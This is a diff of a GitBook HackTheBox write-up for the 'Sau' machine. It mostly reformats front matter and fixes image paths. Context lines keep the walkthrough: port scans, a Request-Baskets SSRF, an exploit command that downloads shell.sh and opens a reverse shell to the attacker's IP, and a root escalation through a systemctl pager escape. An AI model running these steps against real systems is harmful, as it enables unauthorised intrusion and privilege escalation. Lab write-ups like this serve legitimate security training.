@@ -1,14 +1,32 @@
 ---
-title: "Sau HackTheBox Writeup: Request-Baskets SSRF and systemctl Escape"
+title: 'Sau HackTheBox Writeup: Request-Baskets SSRF and systemctl Escape'
 description: >-
-  Sau HackTheBox writeup covering Request-Baskets SSRF, Maltrail command injection and Linux privilege escalation through a systemctl pager.
+  Sau HackTheBox writeup covering Request-Baskets SSRF, Maltrail command
+  injection and Linux privilege escalation through a systemctl pager.
 icon: linux
 layout:
+  width: default
   title:
+    visible: true
+  description:
+    visible: true
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: true
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
+  anchors:
     visible: true
 ---
 
-# Sau
+# Sau HackTheBox Writeup: Request-Baskets SSRF and systemctl Escape
 
 {% embed url="https://app.hackthebox.com/machines/sau" %}
 
@@ -28,7 +46,7 @@ Create a workspace for scan output, content, and exploits.
 mkdir {nmap,content,script,exploit}
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1754).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1754).png" alt=""><figcaption></figcaption></figure>
 
 Start with a full TCP scan. Port `22` and port `55555` are open.
 
@@ -36,7 +54,7 @@ Start with a full TCP scan. Port `22` and port `55555` are open.
 nmap -p- --open -sS -n -PN --min-rate 5000 -vvv 10.129.229.26 -oG allPorts
 ```
 
-<figure><img src="../../../.gitbook/assets/image.png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (2).png" alt=""><figcaption></figcaption></figure>
 
 Identify the exposed service versions.
 
@@ -44,15 +62,15 @@ Identify the exposed service versions.
 nmap -sCV -p22,55555 10.129.229.26 -oN targeted
 ```
 
-<figure><img src="../../../.gitbook/assets/image (1).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1) (1).png" alt=""><figcaption></figcaption></figure>
 
 The HTTP service is Request-Baskets `1.2.1`.
 
-<figure><img src="../../../.gitbook/assets/image (2).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (2) (1).png" alt=""><figcaption></figcaption></figure>
 
 This version is vulnerable to SSRF through basket forwarding.
 
-<figure><img src="../../../.gitbook/assets/image (3).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (3).png" alt=""><figcaption></figcaption></figure>
 
 The vulnerability lets us create a basket that forwards requests to an internal service.
 
@@ -169,11 +187,11 @@ python3 exploit.py -t 10.129.229.26 -p 55555 -b shell --local-ip 10.10.15.2 --lo
 
 The exploit requests the Maltrail login endpoint through the basket. It downloads `shell.sh` and returns a shell.
 
-<figure><img src="../../../.gitbook/assets/image (4).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (4).png" alt=""><figcaption></figcaption></figure>
 
 ### User flag
 
-<figure><img src="../../../.gitbook/assets/image (5).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (5).png" alt=""><figcaption></figcaption></figure>
 
 ## Privilege escalation
 
@@ -185,11 +203,11 @@ sudo -l
 ```
 {% endcode %}
 
-<figure><img src="../../../.gitbook/assets/image (1778).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1778).png" alt=""><figcaption></figcaption></figure>
 
 The user can view the `trail.service` status as root. `systemctl` opens the output in `less`.
 
-<figure><img src="../../../.gitbook/assets/image (1784).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1784).png" alt=""><figcaption></figcaption></figure>
 
 Run the permitted command. Ensure the output opens in the pager.
 
@@ -207,8 +225,8 @@ Inside `less`, run a shell escape.
 
 The resulting shell runs as `root`.
 
-<figure><img src="../../../.gitbook/assets/image (1785).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1785).png" alt=""><figcaption></figcaption></figure>
 
 ### Root flag
 
-<figure><img src="../../../.gitbook/assets/image (1786).png" alt=""><figcaption></figcaption></figure>
+<figure><img src="../../.gitbook/assets/image (1786).png" alt=""><figcaption></figcaption></figure>
